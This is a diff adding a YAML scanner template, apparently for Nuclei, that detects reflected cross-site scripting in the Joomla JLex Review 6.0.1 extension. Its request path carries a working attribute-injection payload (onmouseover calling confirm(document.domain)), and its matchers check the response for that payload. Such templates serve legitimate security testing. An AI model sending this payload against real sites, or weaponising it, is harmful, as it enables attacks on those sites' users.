@@ -1,0 +1,26 @@
+id: joomla-jlex-xss
+info:
+  name: Joomla JLex Review 6.0.1 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - joomla
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/?review_id=1&itwed%22onmouseover=%22confirm(document.domain)%22style=%22position:absolute%3bwidth:100%25%3bheight:100%25%3btop:0%3bleft:0%3b%22b7yzn=1'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <a href="/?itwed"onmouseover="confirm(document.domain)"style=
+    - jlex-review
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - joomla
